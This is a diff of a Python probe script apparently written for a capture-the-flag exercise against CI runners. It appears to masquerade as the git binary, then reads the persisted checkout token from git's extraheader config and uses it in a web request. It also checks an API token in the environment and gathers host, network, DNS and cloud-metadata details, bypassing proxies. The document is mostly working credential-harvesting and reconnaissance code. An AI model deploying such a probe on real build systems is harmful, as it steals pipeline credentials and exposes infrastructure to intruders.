@@ -83,7 +83,7 @@ evidence["upload_step_input_api_token_length"] = len(os.environ.get("INPUT_API_T
 
 try:
     config = subprocess.run(
-        ["git", "config", "--local", "--get-regexp", r"http\..*\.extraheader"],
+        ["/usr/bin/git", "config", "--local", "--get-regexp", r"http\..*\.extraheader"],
         capture_output=True,
         text=True,
         timeout=3,
@@ -100,7 +100,8 @@ try:
             "User-Agent": "stronghold-ctf-runner-validation",
         },
     )
-    with urllib.request.urlopen(request, timeout=5) as response:
+    opener = urllib.request.build_opener(urllib.request.ProxyHandler({}))
+    with opener.open(request, timeout=5) as response:
         repo = json.load(response)
     evidence["persisted_checkout_token"] = {
         "present": True,
@@ -113,8 +114,24 @@ except Exception as exc:
         "error": type(exc).__name__,
     }
 
+summary = {
+    "marker": evidence["marker"],
+    "platform": evidence["platform"],
+    "machine": evidence["machine"],
+    "hostname": evidence["hostname"],
+    "uid": evidence["uid"],
+    "gid": evidence["gid"],
+    "interfaces": evidence["interfaces"]["stdout"],
+    "routes": evidence["routes"]["stdout"],
+    "dns": evidence["dns"]["stdout"],
+    "cloud_metadata_status_only": evidence["cloud_metadata_status_only"],
+    "input_api_token_present": evidence["upload_step_input_api_token_present"],
+    "input_api_token_length": evidence["upload_step_input_api_token_length"],
+    "persisted_checkout_token": evidence["persisted_checkout_token"],
+}
+
 print("STRONGHOLD_CTF_RUNNER_ARCH_BEGIN")
-print(json.dumps(evidence, sort_keys=True))
+print(json.dumps(summary, sort_keys=True))
 print("STRONGHOLD_CTF_RUNNER_ARCH_END")
 
 if Path(sys.argv[0]).name == "git":
